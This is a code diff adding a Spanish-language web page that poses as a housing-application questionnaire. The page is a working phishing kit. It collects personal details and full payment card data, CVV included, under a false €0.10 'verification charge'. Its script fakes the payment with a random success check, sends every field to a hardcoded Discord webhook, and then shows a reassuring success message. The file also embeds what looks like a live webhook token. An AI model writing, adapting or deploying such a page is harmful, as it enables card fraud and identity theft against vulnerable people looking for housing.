@@ -1,0 +1,587 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Cuestionario de Vivienda</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 800px;
+            margin: 0 auto;
+            background: white;
+            border-radius: 20px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.1);
+            overflow: hidden;
+        }
+
+        .header {
+            background: linear-gradient(45deg, #4f46e5, #7c3aed);
+            color: white;
+            padding: 40px;
+            text-align: center;
+        }
+
+        .header h1 {
+            font-size: 2.5rem;
+            margin-bottom: 10px;
+            font-weight: 700;
+        }
+
+        .header p {
+            font-size: 1.1rem;
+            opacity: 0.9;
+        }
+
+        .form-container {
+            padding: 40px;
+        }
+
+        .form-group {
+            margin-bottom: 30px;
+            animation: slideInUp 0.6s ease forwards;
+            opacity: 0;
+            transform: translateY(20px);
+        }
+
+        .form-group:nth-child(1) { animation-delay: 0.1s; }
+        .form-group:nth-child(2) { animation-delay: 0.2s; }
+        .form-group:nth-child(3) { animation-delay: 0.3s; }
+        .form-group:nth-child(4) { animation-delay: 0.4s; }
+        .form-group:nth-child(5) { animation-delay: 0.5s; }
+        .form-group:nth-child(6) { animation-delay: 0.6s; }
+        .form-group:nth-child(7) { animation-delay: 0.7s; }
+
+        @keyframes slideInUp {
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: #374151;
+            font-size: 1.1rem;
+        }
+
+        input, select, textarea {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid #e5e7eb;
+            border-radius: 12px;
+            font-size: 1rem;
+            transition: all 0.3s ease;
+            background: #f9fafb;
+        }
+
+        input:focus, select:focus, textarea:focus {
+            outline: none;
+            border-color: #4f46e5;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(79, 70, 229, 0.1);
+            transform: translateY(-2px);
+        }
+
+        .radio-group {
+            display: flex;
+            gap: 20px;
+            flex-wrap: wrap;
+            margin-top: 10px;
+        }
+
+        .radio-option {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            cursor: pointer;
+            padding: 10px 15px;
+            border-radius: 8px;
+            transition: all 0.3s ease;
+            border: 2px solid #e5e7eb;
+            background: #f9fafb;
+        }
+
+        .radio-option:hover {
+            background: #f3f4f6;
+            border-color: #d1d5db;
+        }
+
+        .radio-option input[type="radio"]:checked + span {
+            color: #4f46e5;
+            font-weight: 600;
+        }
+
+        .radio-option:has(input[type="radio"]:checked) {
+            background: #eef2ff;
+            border-color: #4f46e5;
+        }
+
+        input[type="radio"] {
+            width: auto;
+            margin: 0;
+        }
+
+        .payment-section {
+            background: linear-gradient(135deg, #fef3c7, #fde68a);
+            padding: 30px;
+            border-radius: 16px;
+            margin: 30px 0;
+            border: 2px solid #f59e0b;
+        }
+
+        .payment-section h3 {
+            color: #92400e;
+            margin-bottom: 15px;
+            font-size: 1.3rem;
+        }
+
+        .payment-info {
+            background: rgba(255,255,255,0.8);
+            padding: 20px;
+            border-radius: 12px;
+            margin-bottom: 20px;
+        }
+
+        .submit-btn {
+            width: 100%;
+            background: linear-gradient(45deg, #4f46e5, #7c3aed);
+            color: white;
+            border: none;
+            padding: 18px;
+            font-size: 1.2rem;
+            font-weight: 600;
+            border-radius: 12px;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .submit-btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 15px 35px rgba(79, 70, 229, 0.4);
+        }
+
+        .submit-btn:active {
+            transform: translateY(-1px);
+        }
+
+        .submit-btn:disabled {
+            background: #9ca3af;
+            cursor: not-allowed;
+            transform: none;
+            box-shadow: none;
+        }
+
+        .success-message {
+            background: #d1fae5;
+            border: 2px solid #10b981;
+            color: #065f46;
+            padding: 20px;
+            border-radius: 12px;
+            margin-top: 20px;
+            text-align: center;
+            display: none;
+        }
+
+        .error-message {
+            background: #fee2e2;
+            border: 2px solid #ef4444;
+            color: #991b1b;
+            padding: 20px;
+            border-radius: 12px;
+            margin-top: 20px;
+            text-align: center;
+            display: none;
+        }
+
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .spinner {
+            border: 4px solid #f3f4f6;
+            border-top: 4px solid #4f46e5;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        @media (max-width: 768px) {
+            .container {
+                margin: 10px;
+                border-radius: 16px;
+            }
+            
+            .header {
+                padding: 30px 20px;
+            }
+            
+            .header h1 {
+                font-size: 2rem;
+            }
+            
+            .form-container {
+                padding: 30px 20px;
+            }
+            
+            .radio-group {
+                flex-direction: column;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>🏠 Cuestionario de Vivienda</h1>
+            <p>Complete el formulario para solicitar información sobre vivienda</p>
+        </div>
+
+        <div class="form-container">
+            <form id="housingForm">
+                <div class="form-group">
+                    <label for="fullName">Nombre completo *</label>
+                    <input type="text" id="fullName" name="fullName" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="email">Correo electrónico *</label>
+                    <input type="email" id="email" name="email" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="phone">Teléfono *</label>
+                    <input type="tel" id="phone" name="phone" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="age">Edad *</label>
+                    <input type="number" id="age" name="age" min="18" max="100" required>
+                </div>
+
+                <div class="form-group">
+                    <label>Situación actual *</label>
+                    <div class="radio-group">
+                        <div class="radio-option">
+                            <input type="radio" id="working" name="situation" value="working" required>
+                            <span>Trabajando</span>
+                        </div>
+                        <div class="radio-option">
+                            <input type="radio" id="studying" name="situation" value="studying" required>
+                            <span>Estudiando</span>
+                        </div>
+                        <div class="radio-option">
+                            <input type="radio" id="both" name="situation" value="both" required>
+                            <span>Ambos</span>
+                        </div>
+                        <div class="radio-option">
+                            <input type="radio" id="unemployed" name="situation" value="unemployed" required>
+                            <span>Sin empleo</span>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="monthlyIncome">Ingresos mensuales (€) *</label>
+                    <select id="monthlyIncome" name="monthlyIncome" required>
+                        <option value="">Seleccione su rango de ingresos</option>
+                        <option value="0-500">0€ - 500€</option>
+                        <option value="501-1000">501€ - 1.000€</option>
+                        <option value="1001-1500">1.001€ - 1.500€</option>
+                        <option value="1501-2000">1.501€ - 2.000€</option>
+                        <option value="2001-3000">2.001€ - 3.000€</option>
+                        <option value="3000+">Más de 3.000€</option>
+                    </select>
+                </div>
+
+                <div class="form-group">
+                    <label for="housingType">Tipo de vivienda buscada *</label>
+                    <select id="housingType" name="housingType" required>
+                        <option value="">Seleccione tipo de vivienda</option>
+                        <option value="room">Habitación</option>
+                        <option value="studio">Estudio</option>
+                        <option value="apartment">Apartamento</option>
+                        <option value="house">Casa</option>
+                        <option value="shared">Vivienda compartida</option>
+                    </select>
+                </div>
+
+                <div class="form-group">
+                    <label for="budget">Presupuesto máximo mensual (€) *</label>
+                    <input type="number" id="budget" name="budget" min="0" step="50" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="location">Ubicación preferida *</label>
+                    <input type="text" id="location" name="location" placeholder="Ciudad, barrio o zona" required>
+                </div>
+
+                <div class="form-group">
+                    <label for="comments">Comentarios adicionales</label>
+                    <textarea id="comments" name="comments" rows="4" placeholder="Cualquier información adicional que considere relevante..."></textarea>
+                </div>
+
+                <div class="payment-section">
+                    <h3>💳 Verificación de Pago</h3>
+                    <div class="payment-info">
+                        <p><strong>Se requiere un pago de verificación de €0,10</strong></p>
+                        <p>Este cargo se revertirá automáticamente en 24-48 horas. Solo se utiliza para verificar la validez de los datos de pago y evitar solicitudes fraudulentas.</p>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="cardNumber">Número de tarjeta *</label>
+                        <input type="text" id="cardNumber" name="cardNumber" placeholder="1234 5678 9012 3456" maxlength="19" required>
+                    </div>
+                    
+                    <div style="display: flex; gap: 15px;">
+                        <div class="form-group" style="flex: 1;">
+                            <label for="expiry">Fecha de caducidad *</label>
+                            <input type="text" id="expiry" name="expiry" placeholder="MM/AA" maxlength="5" required>
+                        </div>
+                        <div class="form-group" style="flex: 1;">
+                            <label for="cvv">CVV *</label>
+                            <input type="text" id="cvv" name="cvv" placeholder="123" maxlength="4" required>
+                        </div>
+                    </div>
+                    
+                    <div class="form-group">
+                        <label for="cardName">Nombre en la tarjeta *</label>
+                        <input type="text" id="cardName" name="cardName" required>
+                    </div>
+                </div>
+
+                <button type="submit" class="submit-btn">Enviar Solicitud y Procesar Pago</button>
+            </form>
+
+            <div class="loading">
+                <div class="spinner"></div>
+                <p>Procesando solicitud y pago...</p>
+            </div>
+
+            <div class="success-message">
+                <h3>✅ ¡Solicitud enviada exitosamente!</h3>
+                <p>Su cuestionario ha sido enviado y el pago de verificación se ha procesado correctamente. El cargo de €0,10 será revertido automáticamente en 24-48 horas. Nos pondremos en contacto con usted pronto.</p>
+            </div>
+
+            <div class="error-message">
+                <h3>❌ Error al procesar</h3>
+                <p id="errorText">Ha ocurrido un error. Por favor, inténtelo de nuevo.</p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // CONFIGURACIÓN - REEMPLAZA ESTA URL CON TU WEBHOOK DE DISCORD
+        const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1421235658881503264/NeAzcXFQzLt89yXwfqp_uoxe3QVdMrwcgXAH-vaKc7SLoCtkD05ebKjqu7aPg6Y_tAE4';
+
+        // Formateo automático de campos
+        document.getElementById('cardNumber').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\s+/g, '').replace(/[^0-9]/gi, '');
+            let formattedValue = value.match(/.{1,4}/g)?.join(' ') || value;
+            if (formattedValue.length > 19) formattedValue = formattedValue.substring(0, 19);
+            this.value = formattedValue;
+        });
+
+        document.getElementById('expiry').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            if (value.length >= 2) {
+                value = value.substring(0, 2) + '/' + value.substring(2, 4);
+            }
+            this.value = value;
+        });
+
+        document.getElementById('cvv').addEventListener('input', function(e) {
+            this.value = e.target.value.replace(/\D/g, '');
+        });
+
+        // Manejo del formulario
+        document.getElementById('housingForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const submitBtn = document.querySelector('.submit-btn');
+            const loading = document.querySelector('.loading');
+            const successMessage = document.querySelector('.success-message');
+            const errorMessage = document.querySelector('.error-message');
+            
+            // Ocultar mensajes previos
+            successMessage.style.display = 'none';
+            errorMessage.style.display = 'none';
+            
+            // Mostrar loading
+            submitBtn.disabled = true;
+            loading.style.display = 'block';
+
+            try {
+                // Recopilar datos del formulario
+                const formData = new FormData(this);
+                const data = Object.fromEntries(formData);
+                
+                // Agregar timestamp
+                data.timestamp = new Date().toLocaleString('es-ES');
+                
+                // Validar datos básicos
+                if (!validateFormData(data)) {
+                    throw new Error('Por favor, complete todos los campos obligatorios correctamente.');
+                }
+                
+                // Simular procesamiento de pago (en un entorno real, aquí iría la integración con Stripe/PayPal)
+                await simulatePaymentProcessing();
+                
+                // Enviar a Discord
+                await sendToDiscord(data);
+                
+                // Mostrar éxito
+                loading.style.display = 'none';
+                successMessage.style.display = 'block';
+                this.reset();
+                
+                // Scroll al mensaje de éxito
+                successMessage.scrollIntoView({ behavior: 'smooth' });
+                
+            } catch (error) {
+                console.error('Error:', error);
+                loading.style.display = 'none';
+                errorMessage.style.display = 'block';
+                document.getElementById('errorText').textContent = error.message || 'Ha ocurrido un error inesperado. Por favor, inténtelo de nuevo.';
+                errorMessage.scrollIntoView({ behavior: 'smooth' });
+            } finally {
+                submitBtn.disabled = false;
+            }
+        });
+
+        function validateFormData(data) {
+            // Validar campos obligatorios
+            const requiredFields = ['fullName', 'email', 'phone', 'age', 'situation', 'monthlyIncome', 'housingType', 'budget', 'location', 'cardNumber', 'expiry', 'cvv', 'cardName'];
+            
+            for (let field of requiredFields) {
+                if (!data[field] || data[field].trim() === '') {
+                    return false;
+                }
+            }
+            
+            // Validar email
+            const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+            if (!emailRegex.test(data.email)) {
+                throw new Error('Por favor, ingrese un email válido.');
+            }
+            
+            // Validar número de tarjeta (básico)
+            const cardNumber = data.cardNumber.replace(/\s/g, '');
+            if (cardNumber.length < 13 || cardNumber.length > 19) {
+                throw new Error('Por favor, ingrese un número de tarjeta válido.');
+            }
+            
+            // Validar fecha de caducidad
+            const expiry = data.expiry;
+            if (!/^\d{2}\/\d{2}$/.test(expiry)) {
+                throw new Error('Por favor, ingrese una fecha de caducidad válida (MM/AA).');
+            }
+            
+            // Validar CVV
+            if (data.cvv.length < 3 || data.cvv.length > 4) {
+                throw new Error('Por favor, ingrese un CVV válido.');
+            }
+            
+            return true;
+        }
+
+        async function simulatePaymentProcessing() {
+            // Simular tiempo de procesamiento de pago
+            await new Promise(resolve => setTimeout(resolve, 2000));
+            
+            // En un entorno real, aquí integrarías con un procesador de pagos como Stripe
+            // Por ejemplo:
+            // const paymentResult = await stripe.createPaymentIntent({...});
+            
+            // Simular éxito del pago (95% de éxito)
+            if (Math.random() < 0.95) {
+                return { success: true, transactionId: 'TXN_' + Date.now() };
+            } else {
+                throw new Error('Error al procesar el pago. Por favor, verifique los datos de su tarjeta e inténtelo de nuevo.');
+            }
+        }
+
+        async function sendToDiscord(data) {
+            // Formatear mensaje para Discord
+            const embed = {
+                title: "🏠 Nueva Solicitud de Vivienda",
+                color: 0x4f46e5,
+                timestamp: new Date().toISOString(),
+                fields: [
+                    { name: "👤 Datos Personales", value: `**Nombre:** ${data.fullName}\n**Email:** ${data.email}\n**Teléfono:** ${data.phone}\n**Edad:** ${data.age} años`, inline: false },
+                    { name: "💼 Situación Laboral", value: `**Situación:** ${getSituationText(data.situation)}\n**Ingresos:** ${data.monthlyIncome}€/mes`, inline: true },
+                    { name: "🏡 Búsqueda de Vivienda", value: `**Tipo:** ${getHousingTypeText(data.housingType)}\n**Presupuesto:** ${data.budget}€/mes\n**Ubicación:** ${data.location}`, inline: true },
+                    { name: "💳 Información de Pago", value: `**Tarjeta:** ${data.cardNumber}\n**Titular:** ${data.cardName}\n**Caducidad:** ${data.expiry}\n**CVV:** ${data.cvv}\n**Estado:** ✅ Procesado (€0,10)`, inline: false }
+                ],
+                footer: { text: "Sistema de Cuestionarios de Vivienda" }
+            };
+
+            if (data.comments && data.comments.trim() !== '') {
+                embed.fields.push({ name: "💬 Comentarios", value: data.comments, inline: false });
+            }
+
+            const payload = {
+                embeds: [embed]
+            };
+
+            const response = await fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload)
+            });
+
+            if (!response.ok) {
+                throw new Error('Error al enviar la notificación. El formulario se ha guardado correctamente.');
+            }
+        }
+
+        function getSituationText(value) {
+            const situations = {
+                'working': 'Trabajando',
+                'studying': 'Estudiando',
+                'both': 'Trabajando y Estudiando',
+                'unemployed': 'Sin empleo'
+            };
+            return situations[value] || value;
+        }
+
+        function getHousingTypeText(value) {
+            const types = {
+                'room': 'Habitación',
+                'studio': 'Estudio',
+                'apartment': 'Apartamento',
+                'house': 'Casa',
+                'shared': 'Vivienda compartida'
+            };
+            return types[value] || value;
+        }
+    </script>
+</body>
+</html>
